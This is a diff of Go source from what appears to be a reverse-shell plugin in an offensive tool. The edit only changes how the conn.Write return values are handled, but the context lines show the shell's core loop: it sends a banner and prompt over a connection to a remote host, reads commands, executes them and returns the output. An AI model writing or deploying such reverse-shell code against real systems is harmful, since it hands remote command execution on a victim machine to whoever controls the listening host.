@@ -106,8 +106,8 @@ func (p *ReverseShellPlugin) startNativeReverseShell(ctx context.Context, host s
 
 	// 发送欢迎消息
 	welcomeMsg := fmt.Sprintf("Go Native Reverse Shell - %s/%s\n", runtime.GOOS, runtime.GOARCH)
-	conn.Write([]byte(welcomeMsg))
-	conn.Write([]byte("Type 'exit' to quit\n"))
+	_, _ = conn.Write([]byte(welcomeMsg))
+	_, _ = conn.Write([]byte("Type 'exit' to quit\n"))
 
 	// 创建读取器
 	reader := bufio.NewReader(conn)
@@ -116,14 +116,14 @@ func (p *ReverseShellPlugin) startNativeReverseShell(ctx context.Context, host s
 		// 检查上下文取消
 		select {
 		case <-ctx.Done():
-			conn.Write([]byte("Shell session terminated by context\n"))
+			_, _ = conn.Write([]byte("Shell session terminated by context\n"))
 			return ctx.Err()
 		default:
 		}
 
 		// 发送提示符
 		prompt := fmt.Sprintf("%s> ", getCurrentDir())
-		conn.Write([]byte(prompt))
+		_, _ = conn.Write([]byte(prompt))
 
 		// 读取命令
 		cmdLine, err := reader.ReadString('\n')
@@ -142,7 +142,7 @@ func (p *ReverseShellPlugin) startNativeReverseShell(ctx context.Context, host s
 
 		// 检查退出命令
 		if cmdLine == "exit" {
-			conn.Write([]byte("Goodbye!\n"))
+			_, _ = conn.Write([]byte("Goodbye!\n"))
 			return nil
 		}
 
@@ -150,7 +150,7 @@ func (p *ReverseShellPlugin) startNativeReverseShell(ctx context.Context, host s
 		result := p.executeCommand(cmdLine)
 
 		// 发送结果
-		conn.Write([]byte(result + "\n"))
+		_, _ = conn.Write([]byte(result + "\n"))
 	}
 }
 
